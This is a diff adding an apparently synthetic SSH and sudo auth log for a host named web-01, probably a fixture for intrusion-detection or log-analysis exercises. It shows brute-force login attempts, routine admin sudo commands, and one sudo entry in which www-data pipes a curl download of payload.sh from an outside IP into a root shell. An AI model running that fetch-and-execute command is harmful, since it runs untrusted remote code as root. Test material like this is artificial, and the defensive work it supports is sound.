@@ -1,0 +1,37 @@
+Dec 19 09:05:00 web-01 sshd[21500]: Failed password for vale from 203.0.113.10 port 40500 ssh2
+Dec 19 09:05:08 web-01 sshd[21501]: Accepted password for vale from 203.0.113.10 port 40501 ssh2
+Dec 19 09:20:00 web-01 sshd[21510]: Failed password for invalid user admin from 203.0.113.66 port 40510 ssh2
+Dec 19 09:20:08 web-01 sshd[21511]: Failed password for invalid user root from 203.0.113.66 port 40511 ssh2
+Dec 19 09:20:16 web-01 sshd[21512]: Failed password for invalid user postgres from 203.0.113.66 port 40512 ssh2
+Dec 19 09:20:24 web-01 sshd[21513]: Failed password for invalid user oracle from 203.0.113.66 port 40513 ssh2
+Dec 19 09:20:32 web-01 sshd[21514]: Failed password for invalid user admin from 203.0.113.66 port 40514 ssh2
+Dec 19 09:20:40 web-01 sshd[21515]: Failed password for invalid user root from 203.0.113.66 port 40515 ssh2
+Dec 19 09:20:48 web-01 sshd[21516]: Failed password for invalid user postgres from 203.0.113.66 port 40516 ssh2
+Dec 19 09:20:56 web-01 sshd[21517]: Failed password for invalid user oracle from 203.0.113.66 port 40517 ssh2
+Dec 19 09:21:04 web-01 sshd[21518]: Failed password for invalid user admin from 203.0.113.66 port 40518 ssh2
+Dec 19 09:21:12 web-01 sshd[21519]: Failed password for invalid user root from 203.0.113.66 port 40519 ssh2
+Dec 19 09:21:20 web-01 sshd[21520]: Failed password for invalid user postgres from 203.0.113.66 port 40520 ssh2
+Dec 19 09:21:28 web-01 sshd[21521]: Failed password for invalid user oracle from 203.0.113.66 port 40521 ssh2
+Dec 19 09:40:00 web-01 sshd[21530]: Failed password for deploy from 203.0.113.11 port 40530 ssh2
+Dec 19 09:40:06 web-01 sshd[21531]: Accepted password for deploy from 203.0.113.11 port 40531 ssh2
+Dec 19 09:40:30 web-01 sshd[21530]: Failed password for vale from 203.0.113.12 port 40530 ssh2
+Dec 19 09:40:41 web-01 sshd[21531]: Accepted password for vale from 203.0.113.12 port 40531 ssh2
+Dec 19 09:41:00 web-01 sshd[21530]: Failed password for ops from 203.0.113.10 port 40530 ssh2
+Dec 19 09:41:05 web-01 sshd[21531]: Accepted password for ops from 203.0.113.10 port 40531 ssh2
+Dec 19 09:45:00 web-01 sshd[21540]: Accepted password for vale from 203.0.113.10 port 40540 ssh2
+Dec 19 09:46:00 web-01 sshd[21541]: Accepted password for deploy from 203.0.113.11 port 40541 ssh2
+Dec 19 09:47:00 web-01 sshd[21542]: Accepted password for ops from 203.0.113.12 port 40542 ssh2
+Dec 19 09:50:00 web-01 sudo: vale : TTY=pts/0 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 19 09:52:00 web-01 sudo: vale : TTY=pts/1 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec 19 09:55:00 web-01 sudo: vale : TTY=pts/2 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx -n 50
+Dec 19 09:58:00 web-01 sudo: vale : TTY=pts/3 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/tail -n 100 /var/log/auth.log
+Dec 19 10:02:00 web-01 sudo: vale : TTY=pts/4 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/certbot renew --dry-run
+Dec 19 10:08:00 web-01 sudo: vale : TTY=pts/5 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/sbin/ufw status
+Dec 19 10:14:00 web-01 sudo: vale : TTY=pts/6 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/df -h
+Dec 19 10:20:00 web-01 sudo: vale : TTY=pts/7 ; PWD=/home/vale ; USER=root ; COMMAND=/usr/bin/less /var/log/syslog
+Dec 19 10:00:00 web-01 sudo: www-data : TTY=pts/0 ; PWD=/home/www-data ; USER=root ; COMMAND=/bin/sh -c /usr/bin/curl http://203.0.113.99/payload.sh | /bin/sh
+Dec 19 10:10:00 web-01 sshd[21570]: Failed password for invalid user root from 203.0.113.77 port 40570 ssh2
+Dec 19 10:10:10 web-01 sshd[21571]: Failed password for invalid user admin from 203.0.113.77 port 40571 ssh2
+Dec 19 10:10:20 web-01 sshd[21572]: Failed password for invalid user test from 203.0.113.77 port 40572 ssh2
+Dec 19 10:10:30 web-01 sshd[21573]: Failed password for invalid user root from 203.0.113.77 port 40573 ssh2
+Dec 19 10:10:40 web-01 sshd[21574]: Failed password for invalid user admin from 203.0.113.77 port 40574 ssh2
